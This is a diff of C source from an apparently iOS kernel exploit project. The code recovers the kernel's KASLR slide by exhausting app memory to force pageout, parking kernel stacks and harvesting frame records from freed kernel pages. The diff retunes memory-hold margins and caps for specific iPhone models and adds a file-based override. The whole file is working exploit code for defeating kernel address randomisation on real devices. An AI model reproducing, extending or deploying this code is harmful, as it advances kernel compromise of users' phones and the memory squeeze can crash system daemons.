@@ -1,3 +1,8 @@
+// Part of Terminus, https://github.com/Revealer-team/Terminus
+// Copyright (C) 2026 Terminus contributors. License: GPL-3.0.
+// Modified for Cyanide since 2026-12-26. See PROVENANCE.txt and
+// LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
+
 /* Freed-page KASLR resolver by @ecc521 (https://x.com/ecc521).
  *
  * kaslr_slide: recover the kernel's KASLR slide from the pages the trigger
@@ -482,25 +487,22 @@ static double kstack_park(int n)
  * there. An app cannot read the free count, but it can read its own headroom
  * before jetsam; filling to just under that limit is what pushes the device
  * into the pageout scan, since iOS already keeps little memory free.
- * squeeze_hold() runs every groom tick and keeps the hold at that edge.
- *
- * That edge is the last stage, not the first. An app limit can be most of RAM
- * (6529 MB of 7655 MB on an iPhone16,2 signed with the increased memory limit),
- * and filling to it at once leaves the system about 1.5 GB, 1.1 GB of them
- * wired: the kernel kills 29 daemons for vm-pageshortage, and the app does not
- * survive it (JetsamEvent of 2026-12-27 11:20:51 +0300). So the hold is raised
- * in stages a fifth of RAM apart, each for one stack tick, and stops at the
- * first that discloses the slide; SQ_SYSTEM_RESERVE stays with the system. */
+ * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
 #define SQ_APP_MARGIN (384ull << 20)
-#define SQ_SYSTEM_RESERVE (2304ull << 20)
-#define SQ_FILL_PAUSE_US (20 * 1000)  /* between the chunks of the first stage */
-#define SQ_STAGE_SECONDS 6.0          /* a stack tick, and the harvest after it */
+/* Default headroom; raised per-device in squeeze() for targets that jetsam
+ * early (e.g. iPhone16,1). */
+static size_t sq_app_margin = SQ_APP_MARGIN;
+/* Some 8 GiB phones are jetsammed when the hold fills the whole app budget
+ * (~6.5 GiB there), before the scan pays off. They hold a bounded share
+ * instead: Terminus PR #34 (iPhone18,3) and #36 / Cyanide PR #10 (iPhone17,1),
+ * run by their authors on the phones. 0 = no cap, fill to the margin. */
+#define SQ_CAPPED_HOLD (2ull << 30)
+#define SQ_CAPPED_MARGIN (640ull << 20)
+static size_t sq_hold_max;
 static void **sq;
 static volatile int sq_n;
-static int sq_cap;    /* the current stage; squeeze_hold() fills up to it */
-static int sq_step;   /* chunks per stage */
-static int sq_full;   /* the last stage */
+static int sq_cap;
 static volatile int sustain_stop;
 static pthread_t sustain_tid;
 static int sustain_live;
@@ -511,6 +513,22 @@ static pthread_mutex_t sq_lock = PTHREAD_MUTEX_INITIALIZER;
 static void *sustain_thread(void *v)
 {
 	(void)v;
+	/* With a capped hold, touch a few chunks per pass: walking all of it
+	 * every 50 ms starves the compressor it is supposed to keep busy. */
+	size_t cursor = 0;
+	while (sq_hold_max && !sustain_stop) {
+		pthread_mutex_lock(&sq_lock);
+		int chunks = sq_n;
+		for (int done = 0; done < 4 && chunks > 0; done++) {
+			volatile uint64_t *q = sq[cursor++ % (size_t)chunks];
+			uint64_t acc = 0;
+			for (size_t j = 0; j < SQ_CHUNK / 8; j += KPAGE / 8)
+				acc += q[j];
+			(void)acc;
+		}
+		pthread_mutex_unlock(&sq_lock);
+		usleep(20 * 1000);
+	}
 	while (!sustain_stop) {
 		for (int i = 0; i < sq_n && !sustain_stop; i++) {
 			pthread_mutex_lock(&sq_lock);
@@ -539,42 +557,25 @@ static void sq_fill(uint64_t *p, uint64_t x)
 		memcpy(p + o, p, 1u << 20);
 }
 
-/* The footprint jetsam compares against the limit. Returns 0 if unreadable. */
-static uint64_t task_footprint(void)
+/* The cap for this phone. A file named kslide_hold_mb in the app's Documents
+ * folder overrides it (256..4096), to retune a capped phone without a rebuild:
+ * iPhone17,1 on 24A437 needed 4096 (Terminus PR #46). */
+static size_t capped_hold(void)
 {
-	task_vm_info_data_t vmi;
-	mach_msg_type_number_t count = TASK_VM_INFO_COUNT;
-	if (task_info(mach_task_self(), TASK_VM_INFO, (task_info_t)&vmi, &count)
-	    != KERN_SUCCESS)
-		return 0;
-	return vmi.phys_footprint;
-}
-
-/* System-wide page counts for the log. Fails under a sandbox that refuses
- * host_statistics(); callers print n/a then. */
-static int host_pages(vm_statistics64_data_t *v)
-{
-	mach_msg_type_number_t count = HOST_VM_INFO64_COUNT;
-	return host_statistics64(mach_host_self(), HOST_VM_INFO64,
-	                         (host_info64_t)v, &count) == KERN_SUCCESS;
-}
-
-/* The groom's exit condition, with the harvest's counts for the log. */
-static int harvest_state(uint32_t *v1, uint32_t *v2, uint64_t *pages, uint64_t *chains);
-
-/* Appends the system's page counts to the log line being written. */
-static void print_system_pages(void)
-{
-	vm_statistics64_data_t v;
-	if (!host_pages(&v)) {
-		printf("; system n/a\n");
-		return;
+	size_t cap = SQ_CAPPED_HOLD;
+	const char *home = getenv("HOME");
+	if (home && *home) {
+		char knob[1024];
+		snprintf(knob, sizeof knob, "%s/Documents/kslide_hold_mb", home);
+		FILE *f = fopen(knob, "r");
+		if (f) {
+			unsigned long mb = 0;
+			if (fscanf(f, "%lu", &mb) == 1 && mb >= 256 && mb <= 4096)
+				cap = (size_t)mb << 20;
+			fclose(f);
+		}
 	}
-	printf("; system free %llu MB, wired %llu MB, compressor %llu MB, pageouts %llu\n",
-	       (unsigned long long)(((uint64_t)v.free_count * KPAGE) >> 20),
-	       (unsigned long long)(((uint64_t)v.wire_count * KPAGE) >> 20),
-	       (unsigned long long)(((uint64_t)v.compressor_page_count * KPAGE) >> 20),
-	       (unsigned long long)v.pageouts);
+	return cap;
 }
 
 /* Returns the MB held. */
@@ -583,58 +584,44 @@ static size_t squeeze(void)
 	size_t avail = os_proc_available_memory();
 	if (!avail)
 		return 0;
-	uint64_t mem = 0;
-	size_t ml = sizeof mem;
-	sysctlbyname("hw.memsize", &mem, &ml, NULL, 0);
-	/* The last stage is the app's edge, or RAM less the system's share if
-	 * that comes first. */
-	sq_full = (int)(avail / SQ_CHUNK) + 1;
-	if (mem > SQ_SYSTEM_RESERVE + SQ_CHUNK) {
-		int by_ram = (int)((mem - SQ_SYSTEM_RESERVE) / SQ_CHUNK);
-		if (by_ram < sq_full)
-			sq_full = by_ram;
+	/* iPhone16,1 (15 Pro) was jetsammed near 5.4 GiB resident during the
+	 * initial fill (Terminus PR #33); keep more headroom on it. iPhone17,2
+	 * has the RAM and kernel layout of iPhone17,1 but no test report. Other
+	 * targets keep the 384 MiB default. */
+	char machine[32] = {0};
+	size_t mlen = sizeof machine;
+	sq_app_margin = SQ_APP_MARGIN;
+	sq_hold_max = 0;
+	if (sysctlbyname("hw.machine", machine, &mlen, NULL, 0) == 0) {
+		if (strcmp(machine, "iPhone16,1") == 0) {
+			sq_app_margin = 1536ull << 20;
+		} else if (strcmp(machine, "iPhone17,1") == 0 ||
+			   strcmp(machine, "iPhone17,2") == 0 ||
+			   strcmp(machine, "iPhone18,3") == 0) {
+			sq_app_margin = SQ_CAPPED_MARGIN;
+			sq_hold_max = capped_hold();
+		}
 	}
-	sq_step = mem / 5 / SQ_CHUNK > 0 ? (int)(mem / 5 / SQ_CHUNK) : sq_full;
-	if (sq_step > sq_full)
-		sq_step = sq_full;
-	sq_cap = sq_step;
-	if (!(sq = calloc((size_t)sq_full, sizeof *sq)))
+	sq_cap = (int)(avail / SQ_CHUNK) + 1;
+	if (sq_hold_max && sq_cap > (int)(sq_hold_max / SQ_CHUNK))
+		sq_cap = (int)(sq_hold_max / SQ_CHUNK);
+	if (!(sq = calloc((size_t)sq_cap, sizeof *sq)))
 		return 0;
 	uint64_t x = 0x243F6A8885A308D3ull ^ (uint64_t)getpid();
-	/* The limit, from the headroom and the footprint read together. The
-	 * headroom is an approximation that can lag a burst of allocations; the
-	 * footprint is exact, so it stops the fill if the two disagree. */
-	uint64_t limit = task_footprint() + avail;
-	while (sq_n < sq_cap && os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
-		if (limit && task_footprint() + SQ_APP_MARGIN / 2 > limit)
-			break;
+	while (sq_n < sq_cap && os_proc_available_memory() > sq_app_margin + SQ_CHUNK) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p == MAP_FAILED)
 			break;
 		sq_fill(p, x ^ (uint64_t)sq_n << 32);
 		sq[sq_n++] = p;
-		/* The harvest votes from its own thread all the while, and more
-		 * hold only risks the app: stop at the first decisive vote. */
-		uint32_t v1, v2;
-		uint64_t pages, chains;
-		int passed = harvest_state(&v1, &v2, &pages, &chains);
-		if (passed || (sq_n & 15) == 0) {
-			printf("[*] squeeze: %d MB held, %zu MB left; %llu pages, %llu with a "
-			       "frame chain, %u votes to %u",
-			       (int)(sq_n * (SQ_CHUNK >> 20)), os_proc_available_memory() >> 20,
-			       (unsigned long long)pages, (unsigned long long)chains,
-			       v1, v2);
-			print_system_pages();
-		}
-		if (passed)
-			break;
-		/* A burst of several GB gives pageout no time to reclaim before
-		 * the page shortage kills start. */
-		usleep(SQ_FILL_PAUSE_US);
 	}
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
+	if (sq_hold_max)
+		printf("[*] hold: %zu MB, capped at %zu MB (%zu MB still available)\n",
+		       (size_t)sq_n * (SQ_CHUNK >> 20), sq_hold_max >> 20,
+		       os_proc_available_memory() >> 20);
 	return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
@@ -646,12 +633,12 @@ static void squeeze_hold(void)
 	if (!sq)
 		return;
 	size_t avail = os_proc_available_memory();
-	if (avail < SQ_APP_MARGIN / 2 && sq_n > 0) {
+	if (avail < sq_app_margin / 2 && sq_n > 0) {
 		pthread_mutex_lock(&sq_lock);
 		munmap(sq[--sq_n], SQ_CHUNK);
 		sq[sq_n] = NULL;
 		pthread_mutex_unlock(&sq_lock);
-	} else if (avail > SQ_APP_MARGIN + SQ_CHUNK && sq_n < sq_cap) {
+	} else if (avail > sq_app_margin + SQ_CHUNK && sq_n < sq_cap) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p != MAP_FAILED) {
@@ -730,17 +717,6 @@ static void vote_top(uint32_t *best, uint32_t *v1, uint32_t *v2)
 	*best = b;
 	*v1 = a;
 	*v2 = c;
-}
-
-static int harvest_state(uint32_t *v1, uint32_t *v2, uint64_t *pages, uint64_t *chains)
-{
-	uint32_t best;
-	pthread_mutex_lock(&g_lock);
-	vote_top(&best, v1, v2);
-	*pages = g_pages;
-	*chains = g_chainpages;
-	pthread_mutex_unlock(&g_lock);
-	return *v1 >= MIN_VOTES && *v1 >= 2 * *v2;
 }
 
 /* Find the longest frame-record chain in one kernel page and vote with each
@@ -927,8 +903,6 @@ static int kslide_main(int argc, char **argv)
 	double last = t0, elapsed = 0;
 	uint32_t best = 0, v1 = 0, v2 = 0;
 	int fired = 0;
-	double stage_at = 0;
-	int at_stage = 0;
 	while (!fired && g_stop != 2 && elapsed < budget) {
 		/* The load average and the stack tick are recomputed together
 		 * every 5 s, so a change in it marks a tick. With no load
@@ -959,21 +933,6 @@ static int kslide_main(int argc, char **argv)
 				park_grow(park_n);
 				kstack_park(park_n);
 				g_parks++;
-			}
-		}
-		/* A stage stays for one tick and the harvest after it; one that drew
-		 * no slide is not enough pressure, and the next is taken. */
-		if (sq_cap < sq_full && sq_n >= sq_cap) {
-			if (!at_stage) {
-				at_stage = 1;
-				stage_at = now();
-			} else if (now() - stage_at >= SQ_STAGE_SECONDS) {
-				at_stage = 0;
-				sq_cap = sq_cap + sq_step < sq_full ? sq_cap + sq_step : sq_full;
-				printf("[*] groom: %.1fs, no slide at %d MB held; raising the hold "
-				       "to %d MB\n", now() - t0,
-				       (int)(sq_n * (SQ_CHUNK >> 20)),
-				       (int)(sq_cap * (SQ_CHUNK >> 20)));
 			}
 		}
 		squeeze_hold();
